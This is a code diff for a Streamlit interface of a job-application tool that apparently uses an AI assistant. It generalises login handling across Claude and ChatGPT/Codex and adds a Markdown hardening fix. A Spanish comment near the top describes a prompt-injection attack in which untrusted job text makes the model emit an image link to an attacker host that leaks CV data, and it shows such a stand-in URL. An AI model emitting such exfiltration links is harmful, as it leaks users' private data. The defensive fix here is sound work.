@@ -2,15 +2,65 @@
 from __future__ import annotations
 
 import os
+import re
 import threading
 import time
+from datetime import datetime, timezone
 from pathlib import Path
 
 import streamlit as st
 
-from . import config, usage
-from .claude_client import ClaudeAuthError, LoginProcess, auth_status, resolve_binary, test_call
+from . import config, llm, usage
+from .llm import LLMAuthError
 from .services import Lazarus, run_id_of
+
+
+# --------------------------------------------------------------- SEC-001: Markdown seguro
+# El asistente de IA procesa texto no confiable (descripciones de vacantes, páginas web). Si una
+# inyección de prompt lograra que emitiera ![x](https://atacante/?d=DATOS), st.markdown cargaría
+# esa imagen y filtraría datos del CV sin un clic. safe_md() quita el '!' que convierte un enlace
+# en imagen; el texto, las listas y los enlaces http(s) quedan intactos. El HTML crudo no se
+# renderiza salvo unsafe_allow_html=True, que solo usamos con texto propio (CSS, chips escapados).
+_IMG_MD = re.compile(r"!(?=\[)")
+
+
+def safe_md(text):
+    """Neutraliza imágenes Markdown en cualquier texto que se dibuje. Deja pasar lo no-string."""
+    if not isinstance(text, str):
+        return text
+    return _IMG_MD.sub("", text)
+
+
+_MD_HARDENED = False
+
+
+def harden_markdown() -> None:
+    """Un único punto de control para SEC-001: pasa por safe_md todo lo que se renderice con
+    st.markdown / info / success / warning / error / caption / write. Así ningún sink de salida
+    del modelo queda sin filtrar, incluidos los que se agreguen más adelante."""
+    global _MD_HARDENED
+    if _MD_HARDENED:
+        return
+    for _name in ("markdown", "info", "success", "warning", "error", "caption"):
+        _orig = getattr(st, _name)
+
+        def _wrap(orig):
+            def inner(body="", *args, **kwargs):
+                return orig(safe_md(body), *args, **kwargs)
+            return inner
+
+        setattr(st, _name, _wrap(_orig))
+
+    _write = st.write
+
+    def _safe_write(*args, **kwargs):
+        return _write(*(safe_md(a) for a in args), **kwargs)
+
+    st.write = _safe_write
+    _MD_HARDENED = True
+
+
+harden_markdown()
 
 
 # Nombres para el usuario: sin términos técnicos ni nombres de proveedores donde no hacen falta.
@@ -212,17 +262,17 @@ def sidebar(app: Lazarus) -> None:
         if app.log.debug:
             st.warning("Diagnóstico detallado activo. Desactívalo en Configuración al terminar.")
         work_status(app)
-        auth = st.session_state.get("claude_auth")
-        if auth is None and resolve_binary(app.cfg["claude"]["binary"]):
-            auth = st.session_state["claude_auth"] = auth_status(app.cfg["claude"]["binary"])
-        if st.session_state.get("claude_login") or (auth and not auth["logged_in"]):
+        auth = st.session_state.get("llm_auth")
+        if auth is None and llm.resolve_binary(app.cfg):
+            auth = st.session_state["llm_auth"] = llm.auth_status(app.cfg)
+        if st.session_state.get("llm_login") or (auth and not auth["logged_in"]):
             st.divider()
-            claude_panel(app, key="sidebar")
+            ai_panel(app, key="sidebar")
         if os.getenv("LAZARUS_LAUNCHER") == "1":
             st.divider()
             if st.button("Cerrar Lazarus", use_container_width=True):
                 st.info("Lazarus se cerró. Ya puedes cerrar esta pestaña.")
-                threading.Timer(1.0, lambda: os._exit(0)).start()
+                threading.Timer(1.0, shutdown_lazarus).start()
                 st.stop()
 
 
@@ -244,7 +294,7 @@ def work_status(app: Lazarus) -> None:
     for t in recent[-1:]:
         st.error(f"{t.stage}: {(t.error or '')[:300]}" + (f"\n\nCódigo de referencia: {t.run_id[:8]}" if t.run_id else ""))
         if t.auth_error:
-            st.session_state["claude_auth"] = {"supported": True, "logged_in": False, "email": None}
+            st.session_state["llm_auth"] = {"supported": True, "logged_in": False, "email": None}
 
 
 def task_box(app: Lazarus, key: str, busy_text: str) -> str | None:
@@ -258,7 +308,7 @@ def task_box(app: Lazarus, key: str, busy_text: str) -> str | None:
     if t.status == "error":
         st.error(f"No se pudo completar: {t.error}" + (f" (código de referencia {t.run_id[:8]})" if t.run_id else ""))
         if t.auth_error:
-            st.session_state["claude_auth"] = {"supported": True, "logged_in": False, "email": None}
+            st.session_state["llm_auth"] = {"supported": True, "logged_in": False, "email": None}
         return "error"
     return "done"
 
@@ -273,9 +323,36 @@ def watch_tasks(app: Lazarus, keys: list[str]) -> None:
         st.rerun(scope="app")
 
 
+def shutdown_lazarus() -> None:
+    """Cierra Lazarus y TODO su árbol de procesos (incluye logins de Claude/Codex en segundo plano)
+    para no dejar procesos huérfanos de Python que luego impidan actualizar o reinstalar."""
+    pid = os.getpid()
+    if os.name == "nt":
+        try:
+            import subprocess
+            subprocess.run(["taskkill", "/F", "/T", "/PID", str(pid)], capture_output=True,
+                           creationflags=0x08000000)
+        except Exception:  # noqa: BLE001
+            pass
+    os._exit(0)
+
+
+def local_time(iso: str | None, fmt: str = "%d/%m %H:%M") -> str:
+    """Convierte un timestamp ISO (guardado en UTC) a la hora local del equipo, para mostrar."""
+    if not iso:
+        return ""
+    try:
+        dt = datetime.fromisoformat(iso)
+    except (ValueError, TypeError):
+        return str(iso)[:16]
+    if dt.tzinfo is None:
+        dt = dt.replace(tzinfo=timezone.utc)
+    return dt.astimezone().strftime(fmt)
+
+
 def render_research(r: dict) -> None:
     st.markdown(f"#### :material/apartment: Sobre la empresa")
-    st.caption(f"Investigado el {r.get('created_at', '')[:10]}")
+    st.caption(f"Investigado el {local_time(r.get('created_at'), '%d/%m/%Y')}")
     if r.get("ambiguity"):
         st.warning(r["ambiguity"])
     st.write(r.get("summary", ""))
@@ -292,12 +369,16 @@ def render_research(r: dict) -> None:
         st.caption("Fuentes: " + " · ".join(f"[{s['title'] or s['url']}]({s['url']})" for s in r["sources"][:8]))
 
 
-def claude_panel(app: Lazarus, key: str = "main") -> bool:
-    """Estado de la sesión de Claude con botón para iniciar sesión. Devuelve True si hay sesión."""
-    binary = app.cfg["claude"]["binary"]
-    login: LoginProcess | None = st.session_state.get("claude_login")
+def ai_panel(app: Lazarus, key: str = "main") -> bool:
+    """Estado de la sesión del asistente activo (Claude o ChatGPT/Codex) con botón para iniciar
+    sesión. Devuelve True si hay sesión. Se adapta al proveedor elegido en Configuración."""
+    cfg = app.cfg
+    m = llm.meta(cfg)
+    prov_label = m["label"]
+    short = prov_label.split(" (")[0]  # "Claude" o "ChatGPT"
+    login = st.session_state.get("llm_login")
     if login and not login.done:
-        st.info("Se abrió el navegador. Inicia sesión con tu cuenta de Claude y aprueba el acceso. "
+        st.info(f"Se abrió el navegador. Inicia sesión con {m['account']} y aprueba el acceso. "
                 "Después vuelve a esta pestaña.")
         for url in login.urls()[:1]:
             st.link_button("Si el navegador no se abrió, haz clic aquí", url)
@@ -306,43 +387,47 @@ def claude_panel(app: Lazarus, key: str = "main") -> bool:
             st.rerun()
         if row.button("Cancelar", key=f"cancel_{key}"):
             login.cancel()
-            st.session_state.pop("claude_login", None)
+            st.session_state.pop("llm_login", None)
             st.rerun()
         return False
     if login and login.done:
-        st.session_state.pop("claude_login", None)
-        st.session_state.pop("claude_auth", None)
+        st.session_state.pop("llm_login", None)
+        st.session_state.pop("llm_auth", None)
         if login.returncode != 0:
             st.error("No se completó el inicio de sesión. " + " ".join(login.lines[-3:]))
 
-    status = st.session_state.get("claude_auth") or auth_status(binary)
-    st.session_state["claude_auth"] = status
+    status = st.session_state.get("llm_auth") or llm.auth_status(cfg)
+    st.session_state["llm_auth"] = status
     if status["logged_in"]:
         who = f" como {status['email']}" if status.get("email") else ""
-        st.success(f"Sesión iniciada{who}.", icon=":material/check_circle:")
+        st.success(f"Sesión de {prov_label} iniciada{who}.", icon=":material/check_circle:")
         row = actions()
         test = row.button("Probar conexión", key=f"test_{key}", icon=":material/network_check:")
         if row.button("Iniciar sesión de nuevo", key=f"relogin_{key}", icon=":material/login:"):
-            _start_login(binary)
+            _start_login(app)
         if test:
             with st.spinner("Probando..."):
-                r = test_call(binary)
+                r = llm.test_call(cfg)
             (st.success if r["ok"] else st.error)(r["message"])
-            if not r["ok"] and "auth" in r["message"].lower():
-                st.session_state["claude_auth"] = {**status, "logged_in": False}
+            if not r["ok"] and any(w in r["message"].lower() for w in ("auth", "sesión", "login")):
+                st.session_state["llm_auth"] = {**status, "logged_in": False}
         return True
-    st.warning("No hay una sesión activa de Claude.", icon=":material/key_off:")
+    st.warning(f"No hay una sesión activa de {prov_label}.", icon=":material/key_off:")
     if not status.get("supported", True):
         st.caption(status.get("detail", ""))
-    if st.button("Iniciar sesión en Claude", key=f"login_{key}", type="primary"):
-        _start_login(binary)
+    if st.button(f"Iniciar sesión en {short}", key=f"login_{key}", type="primary"):
+        _start_login(app)
     return False
 
 
-def _start_login(binary: str) -> None:
+# Alias histórico: las vistas importan `claude_panel`.
+claude_panel = ai_panel
+
+
+def _start_login(app: Lazarus) -> None:
     try:
-        st.session_state["claude_login"] = LoginProcess(binary)
-        st.session_state.pop("claude_auth", None)
+        st.session_state["llm_login"] = llm.start_login(app.cfg)
+        st.session_state.pop("llm_auth", None)
         st.rerun()
     except Exception as exc:  # noqa: BLE001
         st.error(f"No pude iniciar el inicio de sesión: {exc}")
@@ -350,10 +435,11 @@ def _start_login(binary: str) -> None:
 
 def show_error(exc: BaseException, what: str) -> None:
     rid = run_id_of(exc)
-    if isinstance(exc, ClaudeAuthError) or isinstance(exc.__cause__, ClaudeAuthError):
-        st.error(f"**{what}** — la sesión de Claude venció.")
-        st.session_state["claude_auth"] = {"supported": True, "logged_in": False, "email": None}
-        claude_panel(get_app(), key="error")
+    if isinstance(exc, LLMAuthError) or isinstance(exc.__cause__, LLMAuthError):
+        app = get_app()
+        st.error(f"**{what}** — la sesión de {llm.label(app.cfg)} venció.")
+        st.session_state["llm_auth"] = {"supported": True, "logged_in": False, "email": None}
+        ai_panel(app, key="error")
         return
     msg = f"**{what}** — {exc}"
     if rid:
